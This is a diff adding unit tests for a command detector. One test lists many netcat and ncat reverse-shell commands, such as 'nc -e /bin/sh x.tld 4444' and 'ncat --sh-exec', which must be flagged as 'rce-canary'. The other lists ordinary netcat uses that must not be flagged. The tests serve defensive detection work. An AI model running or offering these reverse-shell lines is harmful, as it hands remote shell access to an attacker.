@@ -1686,6 +1686,40 @@ class TestT15GapFills(unittest.TestCase):
     def test_ruby_inline_exec_blocked(self):
         self.assertIn("rce-canary", self._ids('ruby -e \'system("id")\''))
 
+    def test_netcat_connect_back_shell_blocked(self):
+        for cmd in ("nc -e /bin/sh x.tld 4444",
+                    "nc x.tld 4444 -e /bin/bash",
+                    "nc -nve /bin/sh x.tld 4444",
+                    "/usr/bin/nc -e sh x.tld 4444",
+                    "busybox nc x.tld 4444 -e sh",
+                    "netcat -c bash x.tld 4444",
+                    "ncat x.tld 4444 -e /bin/bash",
+                    "ncat --sh-exec 'bash -i' x.tld 4444",
+                    "ncat --exec /bin/bash x.tld 4444",
+                    "nc.exe x.tld 4444 -e cmd.exe",
+                    "cd /tmp && nc x.tld 4444 -e python3",
+                    "nc.traditional -e /bin/sh x.tld 4444",
+                    "C:\\tools\\nc.exe -e cmd.exe x.tld 4444",
+                    'nc -e "/bin/sh" x.tld 4444',
+                    "ncat --exec=/bin/bash x.tld 4444",
+                    "$(nc -e /bin/sh x.tld 4444)"):
+            self.assertIn("rce-canary", self._ids(cmd), msg=cmd)
+
+    def test_ordinary_netcat_not_blocked(self):
+        # BSD/macOS nc: -c is CRLF line endings, not a shell to run.
+        for cmd in ("nc -zv db.internal 5432",
+                    "echo hi | nc localhost 8080",
+                    "nc -c api.x.tld 80",
+                    "printf 'GET / HTTP/1.0\\r\\n\\r\\n' | nc -vc x.tld 80",
+                    "nc -w 3 shell.x.tld 22",
+                    "ncat --ssl api.x.tld 443",
+                    "ncat -C mail.x.tld 25",
+                    "grep -e bash nc.log",
+                    "ncdu -e sh",
+                    "nc -e shell.x.tld 80",
+                    "nc -c shellcheck.x.tld 80"):
+            self.assertNotIn("rce-canary", self._ids(cmd), msg=cmd)
+
     def test_legit_data_piping_not_blocked(self):
         for cmd in ("curl -s http://api.x/data | python3 -m json.tool",
                     'node -e "console.log(1+1)"',
